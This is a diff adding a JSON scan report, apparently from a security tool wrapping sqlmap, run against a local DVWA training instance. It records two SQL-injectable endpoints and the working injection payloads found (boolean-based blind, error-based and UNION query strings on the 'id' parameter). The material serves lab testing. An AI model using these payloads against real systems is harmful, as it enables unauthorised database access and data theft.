@@ -1,0 +1,42 @@
+{
+  "tool": "sqlmap_check",
+  "url": "http://localhost:8081",
+  "vulnerable_endpoints": [
+    "/vulnerabilities/sqli/ (parameter id)",
+    "/vulnerabilities/sqli_blind/ (parameter id)"
+  ],
+  "status": "completed",
+  "vulnerable": true,
+  "app_profile": "dvwa",
+  "risk_level": "critical",
+  "endpoints_tested": 2,
+  "test_results": [
+    {
+      "url": "http://localhost:8081/vulnerabilities/sqli/",
+      "param": "id",
+      "status": "completed",
+      "vulnerable": true,
+      "verdict_line": "sqlmap identified the following injection point(s) with a total of 171 HTTP(s) requests:",
+      "payloads": [
+        "Type: boolean-based blind",
+        "Payload: id=1' OR NOT 8202=8202#&Submit=Submit",
+        "Type: error-based",
+        "Payload: id=1' AND EXTRACTVALUE(5389,CONCAT(0x5c,0x716a7a7671,(SELECT (ELT(5389=5389,1))),0x7178767871))-- reNf&Submit=Submit",
+        "Type: UNION query",
+        "Payload: id=1' UNION ALL SELECT NULL,CONCAT(0x716a7a7671,0x614b4e6542436c6b4a525448677171684770646258647a7450736443704a7871584e694d44574a77,0x7178767871)#&Submit=Submit"
+      ]
+    },
+    {
+      "url": "http://localhost:8081/vulnerabilities/sqli_blind/",
+      "param": "id",
+      "status": "completed",
+      "vulnerable": true,
+      "verdict_line": "sqlmap identified the following injection point(s) with a total of 234 HTTP(s) requests:",
+      "payloads": [
+        "Type: boolean-based blind",
+        "Payload: id=1' AND 6412=6412 AND 'PQfH'='PQfH&Submit=Submit"
+      ]
+    }
+  ],
+  "note": "POST endpoints (e.g. login) are not tested by this tool yet"
+}
